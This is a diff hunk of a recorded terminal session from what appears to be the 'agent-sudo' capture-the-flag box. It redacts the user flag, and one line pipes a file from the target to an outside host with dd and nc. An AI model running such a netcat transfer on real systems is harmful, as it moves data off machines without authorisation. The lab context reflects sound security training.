@@ -22,7 +22,7 @@ Last login: Tue Oct 29 14:26:27 2019
 ]0;james@agent-sudo: ~[01;32mjames@agent-sudo[00m:[01;34m~[00m$ ls
 [0m[01;35mAlien_autospy.jpg[0m  user_flag.txt
 ]0;james@agent-sudo: ~[01;32mjames@agent-sudo[00m:[01;34m~[00m$ cat user_flag.txt
-b03d975e8c92a7c04146cfa7a5a313c7
+REDACTED
 ]0;james@agent-sudo: ~[01;32mjames@agent-sudo[00m:[01;34m~[00m$ dd iof[Kf=Alien_autospy.jpg stauts[K[K[Ktus[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[C[1P[1P[1@f[2@(reverse-i-search)`':[C[C[C[C[C[C^C
 ]0;james@agent-sudo: ~[01;32mjames@agent-sudo[00m:[01;34m~[00m$ dd if=Alien_autospy.jpg status=progress | nc 10.8.61.245 4444
 82+1 records in
